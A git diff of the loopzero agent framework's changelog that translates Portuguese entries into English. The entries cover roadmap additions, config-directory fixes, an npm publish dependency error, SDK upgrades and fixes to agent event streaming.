-- Roadmap amended: added M55 — nome de tool com fonte única: validar onde se minta e matar o código morto do gate HITL (`/roadmap-feature tool-name-single-source`). Fecha os 6 achados da revisão de System Design + Design Pattern do fix #145 — dois deles introduzidos pela própria correção (`compileHitlGates` órfão com a lógica duplicada na capability; validação longe do ponto de mintagem, com o `compileTools` público escapando dela).
-- Roadmap amended: added M54 — abrir o seam de `LoopStrategy` (critério de parada injetável) (`/roadmap-feature loop-strategy-seam`)
+- Roadmap amended: added M56: remove EVERY backward-compatibility concession from M55 (`/roadmap-feature no-backcompat-concessions`). Two of the six concessions are the **same pathology M55 existed to fix**, left standing for compatibility: `ToolboxCapability.compile()` is a public method with zero callers, and the exports gate was turned on only for `packages/agents`, leaving the other five workspaces with the blind policy that let "knip clean" pass with an orphan present. Measured: 109 files / 25 exports / 170 orphan types in the monorepo.
+- Roadmap amended: added M55: single-source tool name: validate where it is minted and kill the dead code of the HITL gate (`/roadmap-feature tool-name-single-source`). Closes the 6 findings from the System Design + Design Pattern review of the #145 fix, two of them introduced by the fix itself (orphan `compileHitlGates` with the logic duplicated in the capability; validation far from the minting point, with the public `compileTools` escaping it).
+- Roadmap amended: added M54: open the `LoopStrategy` seam (injectable stop criterion) (`/roadmap-feature loop-strategy-seam`)
 - **Capability core for agent authoring (M52).** `loopzero-agents` gains `Capability` — a two-member contract (`name`, `apply`) that enriches the EXISTING `CompiledAgentOptions` waist instead of inventing a parallel representation. Ships `ModelCapability`/`ToolsCapability`/`skills()`, a `CapabilityRegistry` (unlocks declaring an agent from a config FILE, not only from code), `CapabilityPreset` (a preset behaves as one capability), typed fail-fast conflicts (`CapabilityConflictError` — decorators silently let the last write win; the message reports the value's SHAPE, never its content, since a config-built draft can carry tokens), and `provenance` so composition is auditable. A zero-behavior proof asserts the capability path is deep-equal to BOTH the `defineAgent` path and the decorator compiler at the waist and through the shared `Agent.create` projection — via the file/registry route, and confirmed end-to-end against a real provider. The proof also pins the waist fields no capability expresses yet — derived from the type, with a compile-time exhaustiveness check, and verified to fail in both directions — which is M53's entry criterion. Patterns budget (13 adopted / 8 refused, each justified) recorded in `knowledge-base/adrs/0001-capability-patterns-budget.md`.
 
 ### Added
@@ -6407,29 +6407,29 @@ deve passar a ler `code`.
 
 ### Fixed
 
-- **`appDir` config agora é honrado (dev/build/routes + structure gate).** Terceiro complemento da
-  família `serverDir`/`agentsDir`: `validateProjectStructure` exigia `app/` hardcoded (`Missing
-  required directory: app/`) e o vite-plugin scaneava `app/` fixo, ignorando `config.appDir` (schema
-  já tinha a key com default `'app'`, só o `--target static` a respeitava). Consequência: `appDir:
-  'apps/web'` fazia `loopzero dev` abortar no structure gate. Agora `validateProjectStructure(cwd,
-  config.appDir)` e os comandos `dev`/`build`/`routes` threadam `config.appDir` → o router
-  file-based + SSR/client entry scaneiam o dir custom. Default `'app'` preservado. Permite agrupar
-  frontends sob `apps/` (`apps/web` + `apps/tui`) como OpenCode. (#95)
-- **`agentsDir` config agora é honrado (dev/build/terminal/mcp/start).** Complemento do fix do
-  `serverDir`: o scan de agentes hardcodava `<projectRoot>/agents` ("LOCKED naming") em ~10 lugares
-  (agent-middleware, manifest, agents-typed-client, `loopzero agent`/`mcp`, produção `start`). Agora
-  `config.agentsDir` (nova key no schema, default `'agents'`) é threadado por todos. Permite
-  co-localizar agentes sob um root de domínio (ex: `agentsDir: 'core/agents'`). Default preservado.
-  Verificado: `POST /api/agents/code` acha `core/agents/code.ts` e streama. (#95)
-- **`serverDir` config agora é honrado no `loopzero dev` (e no terminal + produção `start`).** O
-  vite-plugin do dev + `configure-server-hook` + `cli/commands/{dev,agent,start}` hardcodavam
-  `resolve(projectRoot, 'server')` e ignoravam `config.serverDir` (schema tinha a opção com default
-  `'server'`, mas só o `build` a respeitava). Consequência: `serverDir: 'core'` dava 404 em todas as
-  rotas no dev. Agora `dev`/`agent`/`start` threadam `config.serverDir` → o plugin scaneia
-  `<serverDir>/routes` (incluindo o caminho de OpenAPI dev-emit, que também hardcodava `'server'`).
-  Default `'server'` preservado (apps existentes inalterados). Desbloqueia
-  organizar o backend por domínio (`core/`) — usado pelo loopcode e pelo loopcode-v2. (#95)
-- **P0: `loopzero@0.19.0` publicou com deps `workspace:^` — todo `npm install` externo quebrava.** O tarball de `0.19.0` continha `"loopzero-agents": "workspace:^"` e `"loopzero-http": "workspace:^"`; o protocolo `workspace:` só resolve dentro do monorepo, então qualquer app LoopZero fresco falhava no `npm install` (silencioso, exit 1) / `pnpm install` (`ERR_PNPM_WORKSPACE_PKG_NOT_FOUND`). Causa: publish fora do `scripts/publish-coordinated.sh` (`npm publish` não reescreve `workspace:`). Fix: `loopzero@0.19.1` republicado via `pnpm publish`, que reescreve para `^0.33.0`/`^0.5.4`. Encontrado via dogfood npm-strict ao scaffoldar um app novo. (#92)
+- **`appDir` config is now honored (dev/build/routes + structure gate).** Third complement to the
+  `serverDir`/`agentsDir` family: `validateProjectStructure` required a hardcoded `app/` (`Missing
+  required directory: app/`) and the vite-plugin scanned a fixed `app/`, ignoring `config.appDir` (the schema
+  already had the key with default `'app'`, only `--target static` respected it). Consequence: `appDir:
+  'apps/web'` made `loopzero dev` abort at the structure gate. Now `validateProjectStructure(cwd,
+  config.appDir)` and the `dev`/`build`/`routes` commands thread `config.appDir` → the file-based
+  router + SSR/client entry scan the custom dir. Default `'app'` preserved. Lets you group
+  frontends under `apps/` (`apps/web` + `apps/tui`) like OpenCode. (#95)
+- **`agentsDir` config is now honored (dev/build/terminal/mcp/start).** Complement to the
+  `serverDir` fix: the agent scan hardcoded `<projectRoot>/agents` ("LOCKED naming") in ~10 places
+  (agent-middleware, manifest, agents-typed-client, `loopzero agent`/`mcp`, production `start`). Now
+  `config.agentsDir` (new schema key, default `'agents'`) is threaded through all of them. Lets you
+  co-locate agents under a domain root (e.g. `agentsDir: 'core/agents'`). Default preserved.
+  Verified: `POST /api/agents/code` finds `core/agents/code.ts` and streams. (#95)
+- **`serverDir` config is now honored in `loopzero dev` (and in the terminal + production `start`).** The
+  dev vite-plugin + `configure-server-hook` + `cli/commands/{dev,agent,start}` hardcoded
+  `resolve(projectRoot, 'server')` and ignored `config.serverDir` (the schema had the option with default
+  `'server'`, but only `build` respected it). Consequence: `serverDir: 'core'` returned 404 on every
+  route in dev. Now `dev`/`agent`/`start` thread `config.serverDir` → the plugin scans
+  `<serverDir>/routes` (including the OpenAPI dev-emit path, which also hardcoded `'server'`).
+  Default `'server'` preserved (existing apps unchanged). Unblocks
+  organizing the backend by domain (`core/`), as used by loopcode and loopcode-v2. (#95)
+- **P0: `loopzero@0.19.0` was published with `workspace:^` deps, so every external `npm install` broke.** The `0.19.0` tarball contained `"loopzero-agents": "workspace:^"` and `"loopzero-http": "workspace:^"`; the `workspace:` protocol only resolves inside the monorepo, so any fresh LoopZero app failed on `npm install` (silent, exit 1) / `pnpm install` (`ERR_PNPM_WORKSPACE_PKG_NOT_FOUND`). Cause: publishing outside `scripts/publish-coordinated.sh` (`npm publish` does not rewrite `workspace:`). Fix: `loopzero@0.19.1` republished via `pnpm publish`, which rewrites them to `^0.33.0`/`^0.5.4`. Found via npm-strict dogfooding while scaffolding a new app. (#92)
 
 ### Security
 
@@ -6555,13 +6555,13 @@ deve passar a ler `code`.
 ### Changed
 
 - **code-quality allowlist:** exempted the D2 symbol-fab false-positive `virtual:integration:banner` (`fixtures/define-integration/app/page.tsx`) — a Vite virtual module (`virtual:` prefix) the npm-registry probe cannot resolve by design, not a real fabrication (HARD → SOFT_CAP; sunset 2026-09-20; rationale in ADR 0033). Pre-existing finding in an untouched fixture, surfaced by the whole-repo D2 scan. (agents-thinking-event-contract)
-- `loopzero-sdk` atualizado de **2.0.1 para 2.5.0** (minor, aditivo) e adicionada a dependência `loopzero-sdk-tools@^0.2.0` (optional peer) ao `loopzero-agents`, habilitando os sub-paths `loopzero-sdk/compaction`/`skills`/`project` + `buildRepoMap`/`buildEnvContext` que o runtime dos decorators M8 consome. Bump aplicado nos manifests fixos (root, `packages/loopzero`); o peer floor de `loopzero-agents` subiu para `>=2.5.0`. Mudança aditiva — superfície existente do SDK inalterada. (M8)
+- `loopzero-sdk` updated from **2.0.1 to 2.5.0** (minor, additive) and the `loopzero-sdk-tools@^0.2.0` dependency (optional peer) added to `loopzero-agents`, enabling the `loopzero-sdk/compaction`/`skills`/`project` sub-paths + `buildRepoMap`/`buildEnvContext` that the M8 decorator runtime consumes. Bump applied to the pinned manifests (root, `packages/loopzero`); the `loopzero-agents` peer floor rose to `>=2.5.0`. Additive change: the existing SDK surface is unchanged. (M8)
 
-- Changesets: `loopzero` e `create-loopzero` **desvinculados** (`linked: []`) — os pacotes já estavam em linhas de versão divergentes (0.6.0 vs 1.0.15) e são publicados separadamente; o `linked` fazia um patch de `loopzero` saltar 0.6.0→1.0.16 (sinal falso de major). Agora versionam de forma independente. Changeset patch de `loopzero` adicionado para o release **0.6.1** (limpeza de arquitetura behavior-preserving). O publish ocorre via CI (`release.yml`, provenance OIDC) no merge para `main`. ADR 0029. (#arch-report-cleanup)
-- Disposição registrada (ADR 0028) das 3 recomendações cosméticas/heurísticas restantes do `architect-output/architecture-report.md`, após reconciliá-las com `architecture.md` + budgets G6/G11/G13: **(Step 2)** mover os arquivos soltos de `server/` para subdirs foi **deferido** (≈35 sites de churn, 18 deles testes; pioraria a profundidade cross-module do `transformer`; toca o hot file `web-handler.ts` de 639 LoC; não corrige o G6 real); **(Step 5)** renomear `storage-manager`/`channel-manager`/`process-spawn-helpers` foi **declinado** (são conceitos de domínio legítimos — `storage-manager` é público + guardado por testes; `process-spawn-helpers` distingue do irmão `process-spawn.ts`); **(Step 6)** convergência Node/Web **deferida** ao plano ativo `crossval-native-routing-web-fixes`. (#arch-report-cleanup)
-- `validateProjectStructure` movido de `core/` para `config/` para manter `core/` livre de builtins `node:` (era o único importador de `node:fs`/`node:path` em `core/`, violando a Prohibition "Node.js APIs only in adapter layer" do `architecture.md`). O símbolo público `validateProjectStructure` (exportado pelo barrel raiz `loopzero`) é inalterado — todos os testes consumidores (que importam de `'loopzero'`) permanecem verdes sem edição. Novo guard test `tests/unit/core-purity.test.ts` torna a pureza do `core/` enforçável (RED antes da extração, GREEN depois). ADR 0027; `architecture.md` map atualizado. (#arch-report-cleanup)
-- `loopzero-sdk` atualizado de **1.9.0 para 2.0.1** (major). O 2.0 carve-out removeu os sub-paths `loopzero-sdk/rag` + o módulo `voice` (movidos para os pacotes próprios `loopzero-rag`/`loopzero-voice`) e relocou `loopzero-di`/`di-agent`/`orm`/gateways/`react` para outros repos; o **Harness core** (`Agent`, `Run.stream`, `CustomTool`, `Conversation*Storage`) — a única superfície que o framework consome — permanece inalterado (2.0.1 é cleanup interno sem mudança de API). Verificado por grep: nenhum sub-path/módulo removido é importado em `packages/`, `examples/` ou `fixtures/`. Atualizados os 3 manifests fixos (root, `packages/loopzero`, `fixtures/template-default`); o peerDep `>=1.5.0` de `loopzero-agents` já cobre 2.x. Os 2 testes-guarda de versão (`sdk-1-1-0-exports`, `fixture-template-default-canonical-chat`) foram realinhados de `^1.x` para `^2.x` — todas as asserções de API/comportamento do SDK seguem verdes, provando a compatibilidade. Resíduo transitivo conhecido: o pacote publicado `loopzero-http@0.5.4` (consumido só pelos fixtures de serviço) ainda traz `loopzero-sdk@2.0.0` — patch-compatível, sem impacto no core nem no template default. (#sdk-2.0.1-bump)
-- Atualizadas as demais dependências dentro dos ranges semver existentes via `pnpm -r update` (apenas patch/minor — **nenhum outro bump de major**). Destaques: `react`/`react-dom` 19.2.7, `vitest` 4.1.9, `typescript` 5.9.3, `better-sqlite3` 12.11.1, `@playwright/test` 1.61.0, `wrangler` 4.102.0, `unstorage` 1.17.5, `@types/node` 25.9.3. `typecheck`, `build` e `lint` verdes; nenhuma regressão de teste introduzida (as 25 falhas pré-existentes de presença-de-docs/`create-loopzero` dist foram confirmadas idênticas no baseline). (#deps-update-2026-06-19)
+- Changesets: `loopzero` and `create-loopzero` **unlinked** (`linked: []`). The packages were already on divergent version lines (0.6.0 vs 1.0.15) and are published separately; `linked` made a `loopzero` patch jump 0.6.0→1.0.16 (a false major signal). They now version independently. A `loopzero` patch changeset was added for the **0.6.1** release (behavior-preserving architecture cleanup). Publishing happens via CI (`release.yml`, OIDC provenance) on merge to `main`. ADR 0029. (#arch-report-cleanup)
+- Recorded disposition (ADR 0028) of the 3 remaining cosmetic/heuristic recommendations from `architect-output/architecture-report.md`, after reconciling them with `architecture.md` + budgets G6/G11/G13: **(Step 2)** moving the loose `server/` files into subdirs was **deferred** (≈35 churn sites, 18 of them tests; it would worsen the cross-module depth of `transformer`; it touches the 639 LoC hot file `web-handler.ts`; it does not fix the real G6); **(Step 5)** renaming `storage-manager`/`channel-manager`/`process-spawn-helpers` was **declined** (they are legitimate domain concepts: `storage-manager` is public + guarded by tests; `process-spawn-helpers` distinguishes it from the sibling `process-spawn.ts`); **(Step 6)** Node/Web convergence **deferred** to the active plan `crossval-native-routing-web-fixes`. (#arch-report-cleanup)
+- `validateProjectStructure` moved from `core/` to `config/` to keep `core/` free of `node:` builtins (it was the only importer of `node:fs`/`node:path` in `core/`, violating the "Node.js APIs only in adapter layer" Prohibition in `architecture.md`). The public symbol `validateProjectStructure` (exported by the root `loopzero` barrel) is unchanged: every consumer test (importing from `'loopzero'`) stays green without edits. The new guard test `tests/unit/core-purity.test.ts` makes `core/` purity enforceable (RED before the extraction, GREEN after). ADR 0027; `architecture.md` map updated. (#arch-report-cleanup)
+- `loopzero-sdk` updated from **1.9.0 to 2.0.1** (major). The 2.0 carve-out removed the `loopzero-sdk/rag` sub-paths + the `voice` module (moved to their own packages `loopzero-rag`/`loopzero-voice`) and relocated `loopzero-di`/`di-agent`/`orm`/gateways/`react` to other repos; the **Harness core** (`Agent`, `Run.stream`, `CustomTool`, `Conversation*Storage`), the only surface the framework consumes, is unchanged (2.0.1 is internal cleanup with no API change). Verified by grep: no removed sub-path/module is imported in `packages/`, `examples/` or `fixtures/`. Updated the 3 pinned manifests (root, `packages/loopzero`, `fixtures/template-default`); the `loopzero-agents` peerDep `>=1.5.0` already covers 2.x. The 2 version guard tests (`sdk-1-1-0-exports`, `fixture-template-default-canonical-chat`) were realigned from `^1.x` to `^2.x`; every SDK API/behavior assertion stays green, proving compatibility. Known transitive residue: the published package `loopzero-http@0.5.4` (consumed only by the service fixtures) still brings `loopzero-sdk@2.0.0`, which is patch-compatible, with no impact on the core or the default template. (#sdk-2.0.1-bump)
+- Updated the remaining dependencies within existing semver ranges via `pnpm -r update` (patch/minor only, **no other major bump**). Highlights: `react`/`react-dom` 19.2.7, `vitest` 4.1.9, `typescript` 5.9.3, `better-sqlite3` 12.11.1, `@playwright/test` 1.61.0, `wrangler` 4.102.0, `unstorage` 1.17.5, `@types/node` 25.9.3. `typecheck`, `build` and `lint` green; no test regression introduced (the 25 pre-existing docs-presence/`create-loopzero` dist failures were confirmed identical on the baseline). (#deps-update-2026-06-19)
 
 ### Removed
 
@@ -6579,24 +6579,24 @@ real model (OpenRouter), backed by recorded evidence. (loopzero-ai-first M6)
 
 - **The coordinated-release pipeline no longer deadlocks when two interdependent workspace packages bump in the same cut** (#64). `packages/loopzero` consumed `loopzero-agents` and `loopzero-http` by published-version range (`^0.27.0` / `^0.5.4`), so a same-release bump of those packages left `pnpm-lock.yaml` unsatisfiable — the CI `pnpm install --frozen-lockfile` step (which runs before `changeset publish`) failed because the bumped version was not yet on npm (a pre-publish catch-22). They now use `workspace:^`, matching the existing `loopzero-agents → loopzero-http` pattern: pnpm resolves the local package in dev (the lockfile no longer churns on a version bump) and converts `workspace:^` to the identical `^X.Y.Z` range at publish time (verified via `pnpm pack` — the published manifest is byte-identical). No change to any published package's dependency ranges. (#64)
 - **The M0 UIMessageStream walking skeleton now surfaces stream failures to the client instead of silently swallowing them, and the fixture chat route no longer throws on every POST.** `translateToUIMessageStream` emits an ai-sdk `{ type: 'error', errorText }` chunk before closing when the agent reports an `error` event or the underlying iterable throws (previously the error was discarded, so a failed turn rendered as an empty success). The M0 fixture route (`fixtures/ui-message-stream-skeleton/server/routes/chat.ts`) double-read the request body (`await request.json()` after `defineRoute` already parsed+validated it), throwing `body stream already read` on every request; it now consumes the typed `body` handler arg and its Zod schema covers the real `useChat` message shape (removing an `as` cast — Zod stays the single source of truth). `ai` is also declared as an optional `peerDependency` on `loopzero-agents` and `loopzero` so published-package consumers can resolve the `UIMessageChunk` types exposed in the public signatures. (loopzero-ai-first M0)
-- **`loopzero-agents` agora preenche o `input` do evento `tool_call` — antes o card de ferramenta da UI saía em branco (sem mostrar o comando que o agente executou)** (loopzero#58). O `event-translator.ts` lia o argumento da ferramenta de `msg.input ?? msg.arguments`, mas o campo real do `SDKToolUseMessage` do `loopzero-sdk` é **`args`** (`run-D22b53SU.d.ts:486`) — ambos os campos lidos eram `undefined`, então o `input` caía em `{}` e o card aparecia vazio (ex.: `SHELL_EXEC` sem o comando), embora a ferramenta executasse corretamente. A causa-raiz foi confirmada empiricamente por captura ao vivo (Node 24 + OpenRouter real: `msg.args={"command":…}`, `input/arguments=undefined`) e pelo tipo do SDK. Corrigido lendo `msg.args` primeiro (`input: msg.args ?? msg.input ?? msg.arguments ?? {}`), mantendo os campos antigos como fallback defensivo cross-shape. A estratégia mais pesada do blueprint (patch no `tool-call-completed` + relaxar dedup) foi **descartada** porque a captura provou que o caminho onDelta não é usado para tools — os args já chegam completos no evento `running`. Coberto por 3 testes unitários (`event-translator.test.ts`, RED→GREEN: surfaces-args / args-precedence / absent-args→{}) + 2 de integração (`sdk-adapter-streaming.test.ts`, fim-a-fim pelo adapter). Ciclo completo discover→plan→implement com blueprint + plano em `knowledge-base/`. (loopzero#58)
-- **Agent endpoints (`defineAgentEndpoint`) voltaram a transmitir no Node ≥ 23 — antes devolviam um stream SSE vazio (0 bytes) para TODO prompt.** O Node 23 adicionou `http.IncomingMessage.prototype.signal`, um `AbortSignal` que dispara `abort` no instante em que o corpo da requisição termina de ser recebido (`req.complete === true`), **não** quando o cliente desconecta. O `resolveAbortSignal` identificava uma Web `Request` por duck-type ("tem `.signal` com `aborted` + `addEventListener`"); no Node 24 o `IncomingMessage` do Node passou a satisfazer essa forma, então o wrapper retornava o signal de ciclo-de-vida-da-requisição — já abortado quando o handler faz o prime — e o `if (signal.aborted) { controller.close() }` fechava o stream antes do primeiro `yield`. Resultado: toda resposta de agente (chat, tool calls) saía vazia em qualquer app loopzero rodando em Node 24, mesmo funcionando in-process. Corrigido discriminando um `IncomingMessage` do Node (um `EventEmitter`, `typeof r.on === 'function'`) de uma Web `Request` (que não tem `.on`): o `.signal` só é usado direto quando o objeto **não** é uma requisição Node; no caminho Node a desconexão real é amarrada ao fechamento do **socket** (`req.socket.on('close')` — o único evento que significa "cliente foi embora", nunca dispara no fim-do-corpo), com o `'close'` do próprio `req` guardado por `complete` para ignorar o ruído de fim-de-corpo do Node ≥ 23. Regressão coberta por `tests/unit/regression-2-define-agent-endpoint-node23-signal.test.ts` (RED→GREEN); complementa a regression-1 (forma pré-Node-23, sem `.signal`). (loopcode#32 live-test follow-up)
-- `loopzero-agents` agora faz **streaming incremental de tokens** durante a geração: `createSdkAgentStream` passa um `onDelta` para `agent.send()` (a única fonte de tokens incrementais do SDK) e faz merge desses `text_delta` com o `run.stream()`, deduplicando o texto do assistant completo para não emiti-lo em dobro (com fallback para o texto completo quando o provider nunca chama `onDelta`). Antes o adapter consumia só `run.stream()` (mensagens completas) e a UI recebia tudo de uma vez no fim. (#40)
-- `loopzero-agents` agora **preserva a saída de ferramentas** cujo `result` não é string: `tool_result.output` serializa objetos para JSON (`serializeToolOutput`) em vez de descartá-los para `''` (o antigo `asString` devolvia o fallback para não-strings). Strings seguem passthrough; o contrato `string` de `ToolResultEvent.output` é mantido. (#41)
-- `loopzero-agents` agora emite um `tool_call` no **início da ferramenta** (status `running`), com `callId`/`toolName`/`input`, para a UI mostrar o card "rodando" — antes o status `running` retornava `[]` e nenhum card aparecia até o resultado. (#42)
-- O `loopzero-agents` devolvia **resposta vazia e engolia erros** contra um SDK ao vivo porque o `event-translator.ts` lia campos que não existem na união `SDKMessage` real do `loopzero-sdk` (e o `Run.stream()` entrega `SDKMessage` cru direto ao tradutor): o texto do assistant está em `msg.message.content` (não `msg.content`), o `tool_call` usa `call_id` (não `id`), o status é o enum MAIÚSCULO `FINISHED|ERROR|CANCELLED|EXPIRED` (não `done|error`) e o `thinking` traz o texto em `msg.text` (não `content`). Resultado em produção: a resposta do agente nunca aparecia e um status `ERROR` de cloud-run era silenciosamente tratado como sucesso (violação de fail-loud, Regra 8). Corrigido alinhando o tradutor à shape real do SDK (`FINISHED`/`CANCELLED` → `done`; `ERROR`/`EXPIRED` → `error`) + tornando o `done` de fallback do adapter condicional (não duplica o terminal quando o stream já emitiu `FINISHED`). Coberto por contract test no nível do tradutor (`event-translator.test.ts`, 10 casos) + teste end-to-end que atravessa `createSdkAgentStream` → `translateSdkEvent` real com shapes `SDKMessage` genuínas (`sdk-adapter-translation.test.ts`). (re-review NF-1)
-- O loop reflexivo do `@MainLoop({ strategy: 'plan-act-reflect' | 'react' })` ficava **morto contra o SDK real** (rodava sempre 1 round): a decisão de continuação olhava `sawDone` antes de `sawToolResult`, mas o adapter real (`sdk-adapter.ts` + `event-translator.ts`) **sempre** anexa um `done` terminal **sem** `finishReason` ao fim de cada turno — inclusive turnos que usaram ferramentas. Resultado: todo round caía em `stop` e o loop terminava no round 1, mesmo para `plan-act-reflect`. Corrigido reordenando `deriveFinishReason` para que qualquer `tool_result` visto no round prevaleça sobre o `done` nu (turno que usou ferramentas ⇒ continua/reflete; resposta pura de texto ⇒ para; round vazio ⇒ `stop`, EC-1), limitado por `maxIterations`. Coberto por teste de integração com a shape de evento que o `createSdkAgentStream` realmente emite (`[tool_result, done]` no round 1), nos dois on-ramps. (V4-B/V4-C review B1)
-- `/code-quality` (e o gate `/plan-confidence` que faz merge dele) parou de reprovar com **falso-positivos massivos** porque o `knip.json` estava desconfigurado para o monorepo real: o detector de dead-code escaneava `.claude/knowledge-base/references/` (clones de estudo read-only — chegou a reportar 36.867 dead-code "achados" vindos de `mastra`/`astro`/`next.js` etc.) e não declarava as workspaces `packages/{http,agents,create-loopzero}`, mis-flagando templates de scaffolding, examples e adapters de runtime alternativo como código morto. Corrigido: `knip.json` ganhou `ignore` global (`.claude/**`, `**/templates/**`, `**/examples/**`, `**/tests/**`, `**/fixtures/**`, benchmarks) + as 3 workspaces faltantes com seus entry points reais (incl. adapters `bun.ts`/`deno.ts`). O detector de symbol-fabrication (D2) agora também pula `fixtures/` (scaffolding de teste com imports sintéticos, ex: Vite virtual modules) — alinhado ao skip de `referencia/`. Resultado: dead-code 36.867→0, verdict FAIL_HARD→PASS. (V4-A tooling fix)
-- Removido o barrel morto `packages/loopzero/src/cli/cleanup/index.ts` (re-export redundante sem nenhum importador — consumidores usam `./cleanup.js` direto; não estava em `exports`). (V4-A cleanup)
-- README: versões publicadas corrigidas na tabela de pacotes (estavam desatualizadas, induzindo o leitor a erro) — `loopzero` 0.4.0→**0.6.1**, `loopzero-http` 0.5.0→**0.5.4**, `create-loopzero` 0.8.0→**1.0.15**, `loopzero-sdk` 1.7.0→**2.0.1** (3 ocorrências). `loopzero-agents` (0.4.0) já estava correto. Números conferidos contra o npm. (#arch-report-cleanup)
-- README: contadores de teste corrigidos com números reais medidos (badge "566"/Status "635+" estavam errados e inconsistentes) — **717** total (395 `loopzero-http` + 239 `loopzero-agents` + 77 `create-loopzero` + 6 E2E); diagrama de arquitetura atualizado (http 329→395, agents 237→239). Versões dos pacotes-irmãos (auth/plugins/gateways/sdk-*) auditadas contra o npm e já estavam corretas. (#arch-report-cleanup)
-- `release.yml` agora atualiza o npm (`npm install -g npm@latest`) antes do publish. O Node 22 traz npm 10.x, que assina provenance mas **não** autentica via OIDC trusted-publisher (publish sem token exige npm ≥ 11.5.1) — sem isso o `changeset publish` retornava `E404` no `PUT` mesmo com trusted-publisher configurado. (#arch-report-cleanup)
-- `release.yml` agora usa `version: pnpm version-packages` (não `pnpm changeset version`). O bump de `packages/loopzero/package.json` dispara o gate `check:templates` do pre-commit; sem rodar `sync:templates` antes, o commit "Version Packages" do `changesets/action` era rejeitado com "Template drift detected". O script `version-packages` (`changeset version && pnpm sync:templates`) já existia para isso. (#arch-report-cleanup)
-- CI release/build OOM: `release.yml`, `ci.yml` e `release-coordinated.yml` agora setam `NODE_OPTIONS=--max-old-space-size=8192` workflow-wide. O `pnpm build` do `loopzero` (tsup gerando DTS para ~24 entrypoints num worker) estourava o heap default do runner com `ERR_WORKER_OUT_OF_MEMORY`, fazendo o `release.yml` falhar **antes** do `changesets/action` (por isso a PR "Version Packages" do 0.6.1 não era criada — e os runs de release de #7/#8 já falhavam pelo mesmo motivo). Bug pré-existente de infra, não relacionado às mudanças de código. (#arch-report-cleanup)
+- **`loopzero-agents` now fills the `input` of the `tool_call` event. Before, the UI tool card came out blank (without showing the command the agent ran)** (loopzero#58). `event-translator.ts` read the tool argument from `msg.input ?? msg.arguments`, but the real field of `loopzero-sdk`'s `SDKToolUseMessage` is **`args`** (`run-D22b53SU.d.ts:486`). Both fields read were `undefined`, so `input` fell back to `{}` and the card showed empty (e.g. `SHELL_EXEC` without the command), even though the tool ran correctly. The root cause was confirmed empirically by a live capture (Node 24 + real OpenRouter: `msg.args={"command":…}`, `input/arguments=undefined`) and by the SDK type. Fixed by reading `msg.args` first (`input: msg.args ?? msg.input ?? msg.arguments ?? {}`), keeping the old fields as a defensive cross-shape fallback. The blueprint's heavier strategy (patching `tool-call-completed` + relaxing dedup) was **discarded** because the capture proved the onDelta path is not used for tools: the args already arrive complete in the `running` event. Covered by 3 unit tests (`event-translator.test.ts`, RED→GREEN: surfaces-args / args-precedence / absent-args→{}) + 2 integration tests (`sdk-adapter-streaming.test.ts`, end to end through the adapter). Full discover→plan→implement cycle with blueprint + plan in `knowledge-base/`. (loopzero#58)
+- **Agent endpoints (`defineAgentEndpoint`) stream again on Node ≥ 23. Before, they returned an empty SSE stream (0 bytes) for EVERY prompt.** Node 23 added `http.IncomingMessage.prototype.signal`, an `AbortSignal` that fires `abort` the moment the request body finishes being received (`req.complete === true`), **not** when the client disconnects. `resolveAbortSignal` identified a Web `Request` by duck-typing ("has `.signal` with `aborted` + `addEventListener`"); on Node 24, Node's `IncomingMessage` started to satisfy that shape, so the wrapper returned the request-lifecycle signal (already aborted when the handler primes) and `if (signal.aborted) { controller.close() }` closed the stream before the first `yield`. Result: every agent response (chat, tool calls) came out empty in any loopzero app running on Node 24, even though it worked in-process. Fixed by telling a Node `IncomingMessage` (an `EventEmitter`, `typeof r.on === 'function'`) apart from a Web `Request` (which has no `.on`): `.signal` is only used directly when the object is **not** a Node request; on the Node path the real disconnect is tied to the **socket** close (`req.socket.on('close')`, the only event that means "the client went away", it never fires at end-of-body), with the `req`'s own `'close'` guarded by `complete` to ignore Node ≥ 23 end-of-body noise. Regression covered by `tests/unit/regression-2-define-agent-endpoint-node23-signal.test.ts` (RED→GREEN); complements regression-1 (pre-Node-23 shape, no `.signal`). (loopcode#32 live-test follow-up)
+- `loopzero-agents` now does **incremental token streaming** during generation: `createSdkAgentStream` passes an `onDelta` to `agent.send()` (the SDK's only source of incremental tokens) and merges those `text_delta` with `run.stream()`, deduplicating the full assistant text so it is not emitted twice (with a fallback to the full text when the provider never calls `onDelta`). Before, the adapter consumed only `run.stream()` (complete messages) and the UI received everything at once at the end. (#40)
+- `loopzero-agents` now **preserves tool output** whose `result` is not a string: `tool_result.output` serializes objects to JSON (`serializeToolOutput`) instead of discarding them as `''` (the old `asString` returned the fallback for non-strings). Strings still pass through; the `string` contract of `ToolResultEvent.output` is kept. (#41)
+- `loopzero-agents` now emits a `tool_call` at **tool start** (status `running`), with `callId`/`toolName`/`input`, so the UI shows the "running" card. Before, the `running` status returned `[]` and no card appeared until the result. (#42)
+- `loopzero-agents` returned an **empty response and swallowed errors** against a live SDK because `event-translator.ts` read fields that do not exist in `loopzero-sdk`'s real `SDKMessage` union (and `Run.stream()` hands raw `SDKMessage` straight to the translator): the assistant text is in `msg.message.content` (not `msg.content`), `tool_call` uses `call_id` (not `id`), the status is the UPPERCASE enum `FINISHED|ERROR|CANCELLED|EXPIRED` (not `done|error`) and `thinking` carries its text in `msg.text` (not `content`). Result in production: the agent response never appeared and a cloud-run `ERROR` status was silently treated as success (a fail-loud violation, Rule 8). Fixed by aligning the translator with the real SDK shape (`FINISHED`/`CANCELLED` → `done`; `ERROR`/`EXPIRED` → `error`) + making the adapter's fallback `done` conditional (it does not duplicate the terminal when the stream already emitted `FINISHED`). Covered by a translator-level contract test (`event-translator.test.ts`, 10 cases) + an end-to-end test that goes through `createSdkAgentStream` → the real `translateSdkEvent` with genuine `SDKMessage` shapes (`sdk-adapter-translation.test.ts`). (re-review NF-1)
+- The `@MainLoop({ strategy: 'plan-act-reflect' | 'react' })` reflective loop was **dead against the real SDK** (it always ran 1 round): the continuation decision checked `sawDone` before `sawToolResult`, but the real adapter (`sdk-adapter.ts` + `event-translator.ts`) **always** appends a terminal `done` **without** `finishReason` at the end of each turn, including turns that used tools. Result: every round fell into `stop` and the loop ended at round 1, even for `plan-act-reflect`. Fixed by reordering `deriveFinishReason` so any `tool_result` seen in the round wins over the bare `done` (a turn that used tools ⇒ continues/reflects; a pure text answer ⇒ stops; an empty round ⇒ `stop`, EC-1), bounded by `maxIterations`. Covered by an integration test with the event shape `createSdkAgentStream` actually emits (`[tool_result, done]` in round 1), on both on-ramps. (V4-B/V4-C review B1)
